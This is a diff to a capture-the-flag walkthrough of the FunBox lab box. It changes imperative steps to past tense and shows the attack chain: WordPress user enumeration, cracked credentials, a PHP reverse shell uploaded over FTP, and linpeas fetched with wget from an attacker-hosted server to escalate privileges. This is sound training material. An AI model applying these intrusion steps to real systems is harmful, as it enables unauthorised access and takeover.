@@ -2,7 +2,7 @@
 
 ## Initial access
 
-Run `autorecon` to enumerate the target:
+Ran `autorecon` to enumerate the target:
 
 ```
 sudo autorecon 192.168.249.77
@@ -28,9 +28,9 @@ Open ports discovered:
     - Other WordPress-related subdirectories
 - **33060** — MySQL (MySQL X protocol listener)
 
-Browse to `http://funbox.fritz.box`. The site is running WordPress. The `robots.txt` file disallows access to `/secret/`, which displays "No secrets here. Try harder!"
+Browsed to `http://funbox.fritz.box`. The site is running WordPress. The `robots.txt` file disallows access to `/secret/`, which displays "No secrets here. Try harder!"
 
-Run `wpscan` to enumerate WordPress users:
+Ran `wpscan` to enumerate WordPress users:
 
 ```
 wpscan --url http://funbox.fritz.box/ -e u
@@ -49,7 +49,7 @@ Valid credential combinations found:
 - `admin:iubire`
 - `joe:12345`
 
-Login as `admin` at `http://funbox.fritz.box/wp-login.php` using `admin:iubire`. Attempt to update the `twentyseventeen` theme's `404.php` with a PHP reverse shell via the theme editor — the change is reverted with the message "You will need to upload your PHP file change by some other means, such as by using SFTP."
+Logged in as `admin` at `http://funbox.fritz.box/wp-login.php` using `admin:iubire`. Attempt to update the `twentyseventeen` theme's `404.php` with a PHP reverse shell via the theme editor — the change is reverted with the message "You will need to upload your PHP file change by some other means, such as by using SFTP."
 
 Try logging in via FTP as `admin` with `admin:iubire` — fails. Try logging in as `joe` with `joe:12345` — succeeds.
 
@@ -90,7 +90,7 @@ local: reverse_shell.php remote: reverse_shell.php
 5495 bytes sent in 00:00 (126.52 KiB/s)
 ```
 
-Browse to `http://funbox.fritz.box/reverse_shell.php` and catch the reverse shell with `penelope`:
+Browsed to `http://funbox.fritz.box/reverse_shell.php` and catch the reverse shell with `penelope`:
 
 ```
 www-data@lab-pg-20-ubuntu20-funbox-245-199:/$ whoami
@@ -116,7 +116,7 @@ Credit: [Sanaullah Aman Korai — FunBox Walkthrough: Proving Grounds Play](http
 
 ## Privilege escalation
 
-Upload `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
+Uploaded `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
 
 ```
 python3 -m http.server 9001
@@ -132,7 +132,7 @@ www-data@lab-pg-20-ubuntu20-funbox-245-199:/tmp$ which wget
 www-data@lab-pg-20-ubuntu20-funbox-245-199:/tmp$ wget http://192.168.45.189:9001/linux/enum/linpeas.sh
 ```
 
-Run `linpeas.sh` to enumerate privilege escalation vectors:
+Ran `linpeas.sh` to enumerate privilege escalation vectors:
 
 ```
 www-data@lab-pg-20-ubuntu20-funbox-245-199:/tmp$ chmod +x linpeas.sh
@@ -170,7 +170,7 @@ joe@lab-pg-20-ubuntu20-funbox-245-199:~$ ed
 joe@lab-pg-20-ubuntu20-funbox-245-199:/tmp$ export PATH=/usr/local/sbin:/usr/sbin:/sbin:/usr/local/bin:/usr/bin:/bin
 ```
 
-Upload and run `linpeas.sh` again as `joe`. No new important findings.
+Uploaded and run `linpeas.sh` again as `joe`. No new important findings.
 
 Explore MySQL with the WordPress credentials discovered by `linpeas`:
 
